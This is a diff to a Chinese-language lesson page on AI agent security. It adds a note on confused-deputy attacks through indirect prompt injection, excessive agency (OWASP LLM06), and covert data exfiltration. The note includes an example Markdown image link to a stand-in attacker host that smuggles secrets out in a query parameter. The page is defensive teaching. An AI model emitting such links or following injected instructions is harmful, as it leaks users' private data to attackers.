@@ -96,6 +96,7 @@
     <figcaption>核心防御思想是“数据平面与权限平面彻底分离”：外部资料可以影响模型思考，但绝不能赋予新权限；模型自报的置信度也只是一段文本声明，绝不参与权限判定。</figcaption>
   </figure>
   <p>在提示词里标注角色分隔、提醒模型警惕注入当然有辅助作用，但大模型的行为本质上是概率性的，<strong>软性的提示词防线总有被绕过的可能</strong>。落实<strong>最小权限（Least Privilege）</strong>与<strong>能力边界（Capability Boundaries）</strong>，能限制错误提议造成的后果。已获准的工具仍可能被用错对象，因此还要检查实际的数据访问。</p>
+  <aside class="note"><strong>三类高频安全概念与隐蔽外泄通道：</strong>① <strong>混淆代理人（Confused Deputy）</strong>：Agent 本身持有比外部文档更高的权限，间接提示注入诱导它替攻击者滥用自身合法权限；② <strong>OWASP LLM06 过度授权（Excessive Agency）</strong>：给 Agent 挂了超出当前任务所需的写权限、无限制网络或高危工具，哪怕模型只出现一次误判就造成不可逆后果；③ <strong>合法通道数据外带（Data Exfiltration）</strong>：即使关闭了 <code>shell</code>，若允许模型调用带任意收件人的发信工具、自由 URL 抓取，或者前端直接渲染模型输出中的外部 Markdown 图片链接（如 <code>![x](https://attacker.example/collect?secret=...)</code>），攻击者依然可能把上下文里的私密数据拼在查询参数里偷偷带出。因此除了工具白名单，外发目标与渲染层同样需要白名单隔离。</aside>
 </section>
 
 <section class="article-section" id="guard-policy">
@@ -333,10 +334,10 @@ python3 -m unittest discover -s labs/agent_harness -p 'test_*.py' -v</pre>
 <nav class="chapter-pagination" id="chapterPagination" aria-label="章节切换"></nav>
 </main>
 </div>
-<script src="assets/curriculum.js?v=57f23ba874d5"></script>
-<script src="assets/lesson.js?v=eabfb5db6d07"></script>
+<script src="assets/curriculum.js?v=447d93cd8888"></script>
+<script src="assets/lesson.js?v=218786944f3a"></script>
 <script src="assets/agent-tool-boundaries.js"></script>
 <script src="assets/agent-guardrails.js?v=e80865162bc0"></script>
-<script src="assets/study.js?v=b97545e78f81"></script>
+<script src="assets/study.js?v=52f1afed62d1"></script>
 </body>
 </html>
